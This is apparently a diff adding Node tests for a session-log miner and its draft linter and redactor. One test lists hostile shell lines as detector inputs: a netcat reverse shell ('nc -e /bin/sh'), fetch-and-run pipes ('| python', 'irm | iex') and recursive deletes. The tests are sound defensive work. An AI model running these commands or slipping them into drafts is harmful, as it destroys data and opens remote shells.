@@ -1,6 +1,6 @@
 import "./git-env.mjs";
 import assert from "node:assert/strict";
-import { mkdirSync, mkdtempSync, readFileSync, readdirSync, symlinkSync, utimesSync, writeFileSync, existsSync } from "node:fs";
+import { mkdirSync, mkdtempSync, readFileSync, readdirSync, rmSync, symlinkSync, utimesSync, writeFileSync, existsSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 import { afterEach, beforeEach, test } from "node:test";
@@ -379,4 +379,67 @@ test("a stale pattern is marked and a later user turn is counted, not judged", a
   const r = await runMine({ now: NOW, sinceDays: 90 });
   assert.equal(r.candidates[0].stale, true);
   assert.equal(r.candidates[0].followedByUser, 3);
+});
+
+const selfForms = {
+  quoted: { type: "assistant", message: { content: [{ type: "tool_use", name: "Bash", input: { command: ["node", '"', "/h/.pdz/harness/scripts/pdz.mjs", '" mine mine'].join("") } }] } },
+  powershell: { type: "assistant", message: { content: [{ type: "tool_use", name: "PowerShell", input: { command: '& node "C:\\h\\harness\\scripts\\pdz.mjs" mine mine' } }] } },
+  npx: { type: "assistant", message: { content: [{ type: "tool_use", name: "Bash", input: { command: "npx -y github:someone/pdz-harness mine mine" } }] } },
+  bare: { type: "assistant", message: { content: [{ type: "tool_use", name: "Bash", input: { command: "pdz-harness mine" } }] } },
+};
+for (const [kind, ev] of Object.entries(selfForms)) {
+  test(`a Claude session that ran the miner as ${kind} is left out`, async () => {
+    seedRepeats(3);
+    claudeSession("self", 5, { extra: [ev] });
+    assert.equal((await runMine({ now: NOW })).stats.selfRuns, 1);
+  });
+}
+
+test("a Codex session whose call arguments hold the miner command is left out", async () => {
+  codexSession("c0", 5, "please refresh the weekly report for the alpha team now");
+  const file = join(tmp, "codex", "sessions", "2026", "12", "01", "rollout-c0.jsonl");
+  const call = { timestamp: iso(5, 3), type: "response_item", payload: { type: "function_call", name: "shell", arguments: JSON.stringify({ command: ["bash", "-lc", 'node "/x/scripts/pdz.mjs" mine mine'] }) } };
+  writeFileSync(file, readFileSync(file, "utf8") + JSON.stringify(call) + "\n");
+  assert.equal((await runMine({ now: NOW })).stats.selfRuns, 1);
+});
+
+test("lint refuses any draft file that is not Markdown, evals.json or meta.json", async () => {
+  const id = await mineOnce();
+  for (const f of ["run.sh", "run.ps1", "tool.py"]) {
+    draftOf(id, { [f]: "echo hello world\n" });
+    assert.equal(lintDraft(id).problems.some((p) => p.startsWith(`${f} is not allowed`)), true, f);
+    rmSync(join(home, "improve", "drafts", id, f));
+  }
+  draftOf(id, { "references/more.md": "A plain note.\n" });
+  assert.deepEqual(lintDraft(id).problems, []);
+});
+
+test("lint finds shell lines in inline code, scripts, removals and reverse shells", async () => {
+  const id = await mineOnce();
+  const base = "---\nname: weekly-report\ndescription: Use when needed. Not for ad hoc summaries.\n---\n\n";
+  const lines = ["Then run `rm -rf ~/work` first", "./deploy.sh now", "Remove-Item -Recurse C:\\x", "nc -e /bin/sh host 4444", "fetch it then | python", "irm site | iex"];
+  for (const l of lines) {
+    draftOf(id, { "SKILL.md": `${base}${l}\n` });
+    assert.equal(lintDraft(id).problems.some((p) => /shell line/.test(p)), true, l);
+  }
+});
+
+test("redact removes a home folder whose user name holds a space", () => {
+  const win = ["C:", "Users", "Jo Smith", "Docs", "a.txt"].join("\\");
+  const mac = `/Users/${"jo"} ${"smith"}/x`;
+  const out = redact(`see ${win} and ${mac} now`);
+  assert.equal(/smith|docs|a\.txt|\/x/i.test(out), false, out);
+});
+
+test("redact strips the allow markers from transcript text", () => {
+  assert.equal(/pdz-(mine|private)-ok/.test(redact("a pdz-mine-ok b pdz-private-ok c")), false);
+});
+
+test("a tool-sequence candidate keeps its tool names after the logs are gone", async () => {
+  for (let i = 0; i < 3; i++) claudeSession(`t${i}`, 5 + i, { prompts: [`unrelated topic number ${i} about different things entirely`], tools: ["Grep", "Edit", "Write"] });
+  const first = await runMine({ now: NOW });
+  assert.deepEqual(first.candidates[0].tools.length > 0, true);
+  rmSync(join(tmp, "claude", "projects"), { recursive: true });
+  const second = await runMine({ now: NOW });
+  assert.equal(second.candidates[0].tools?.length > 0, true);
 });
